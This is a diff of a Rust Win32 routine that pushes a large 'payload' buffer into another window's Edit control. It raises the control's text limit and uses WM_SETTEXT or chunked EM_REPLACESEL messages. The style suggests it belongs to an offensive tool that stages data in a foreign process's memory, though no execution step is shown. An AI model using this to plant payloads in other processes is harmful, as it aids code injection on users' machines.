@@ -1,25 +1,89 @@
-use windows::Win32::Foundation::{HWND, LPARAM, WPARAM};
-use windows::Win32::UI::WindowsAndMessaging::{IsWindow, SendMessageW, WM_SETTEXT};
+use windows::Win32::Foundation::{HWND, LPARAM, LRESULT, WPARAM};
+use windows::Win32::UI::WindowsAndMessaging::{
+    IsWindow, SendMessageW, WM_GETTEXTLENGTH, WM_SETTEXT,
+};
+
+const EM_SETLIMITTEXT: u32 = 0x00C5;
+const EM_SETSEL: u32 = 0x00B1;
+const EM_REPLACESEL: u32 = 0x00C2;
+
+const CHUNK_SIZE: usize = 1024 * 1024; // 1 MB per message
 
 pub fn send_message(target_window: HWND, raw_data: &mut Vec<u8>) -> bool {
     unsafe {
         if !IsWindow(Some(target_window)).as_bool() {
-            println!("Error sending message HWND is not an active window");
+            println!("[-] HWND is not an active window");
             return false;
         }
-        let w_param: WPARAM = WPARAM(0);
-        let l_param: LPARAM = LPARAM(raw_data.as_mut_ptr() as isize);
 
-        println!("[+] Sending message....");
+        // 2 payload bytes = 1 wchar
+        if raw_data.len() % 2 == 1 {
+            raw_data.push(0x00); // never split a code-unit pair
+        }
+        raw_data.extend_from_slice(&[0x00, 0x00]); // NUL wchar terminator
 
-        let result: windows::Win32::Foundation::LRESULT = SendMessageW(target_window, WM_SETTEXT, Some(w_param), Some(l_param));
+        let chars = raw_data.len() / 2;
 
-        if result.0 != 0 {
-            println!("[+] Successfully sent message...");
+        // raise the Edit control's text limit to the counts TCHARs
+        // required for the EM_REPLACESEL
+        let limit = chars.saturating_add(1024).min(0x7FFF_FFFE);
+        SendMessageW(
+            target_window,
+            EM_SETLIMITTEXT,
+            Some(WPARAM(limit)),
+            Some(LPARAM(0)),
+        );
+
+        println!(
+            "[+] limit={} chars, sending {} bytes...",
+            limit,
+            raw_data.len() - 2
+        );
+
+        let ok = if chars <= CHUNK_SIZE / 2 {
+            // small payload: one wholesale replace
+            let result: LRESULT = SendMessageW(
+                target_window,
+                WM_SETTEXT,
+                Some(WPARAM(0)),
+                Some(LPARAM(raw_data.as_ptr() as isize)),
+            );
+            result.0 != 0
         } else {
-            println!("[-] Error sending message...");
-            return false;
+            // large payload: chunked appends at the current end of text
+            for chunk in raw_data.chunks(CHUNK_SIZE) {
+                let mut buf = chunk.to_vec();
+                buf.extend_from_slice(&[0x00, 0x00]); // EM_REPLACESEL also needs a terminator
+
+                let len = SendMessageW(
+                    target_window,
+                    WM_GETTEXTLENGTH,
+                    Some(WPARAM(0)),
+                    Some(LPARAM(0)),
+                )
+                .0 as usize;
+
+                SendMessageW(
+                    target_window,
+                    EM_SETSEL,
+                    Some(WPARAM(len)),
+                    Some(LPARAM(len as isize)),
+                );
+                SendMessageW(
+                    target_window,
+                    EM_REPLACESEL,
+                    Some(WPARAM(0)),
+                    Some(LPARAM(buf.as_ptr() as isize)),
+                );
+            }
+            true
+        };
+
+        if ok {
+            println!("[+] payload written into the Edit control");
+        } else {
+            println!("[-] write failed (target OOM, or limit still hit)");
         }
-        true
+        ok
     }
 }
